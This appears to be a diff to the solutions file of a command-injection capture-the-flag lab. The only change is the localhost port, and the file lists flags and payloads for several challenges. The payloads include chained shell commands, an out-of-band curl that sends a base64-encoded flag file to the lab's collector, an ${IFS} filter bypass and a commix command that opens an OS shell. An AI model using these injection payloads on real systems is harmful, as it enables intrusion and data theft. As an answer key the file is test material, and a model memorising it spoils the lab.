@@ -1,6 +1,6 @@
 # Solutions — Command Injection (shellbox)
 
-Intended path + flag for each lab. All payloads assume the app on `http://127.0.0.1:8080`.
+Intended path + flag for each lab. All payloads assume the app on `http://127.0.0.1:8082`.
 URL-encode where needed.
 
 ---
@@ -30,7 +30,7 @@ project=x; cat /flags/redirect.flag > /var/www/html/u_redirect/store/out.txt
 ### 4 · HookTest — `oob`  →  `FLAG{cmdi_2d71e4a9}`
 No output, no readable web dir — exfil out-of-band to the built-in collector:
 ```
-url=x; curl http://127.0.0.1:8080/u_oob/log.php?d=$(cat /flags/oob.flag|base64)
+url=x; curl http://127.0.0.1:8082/u_oob/log.php?d=$(cat /flags/oob.flag|base64)
 # read the collector panel, base64 -d the value
 ```
 
@@ -72,7 +72,7 @@ svc=web&tag=;cat${IFS}/flags/capstone.flag
 ### 10 · ServerTools — `commix`  →  `FLAG{cmdi_1b4fd9c6}`
 Unfiltered injection in the `host` POST field, output reflected. Automate it:
 ```
-commix --url="http://127.0.0.1:8080/u_commix/" --data="host=127.0.0.1" --os-shell
+commix --url="http://127.0.0.1:8082/u_commix/" --data="host=127.0.0.1" --os-shell
 # then: cat /flags/commix.flag
 # by hand: host=127.0.0.1;cat /flags/commix.flag
 ```
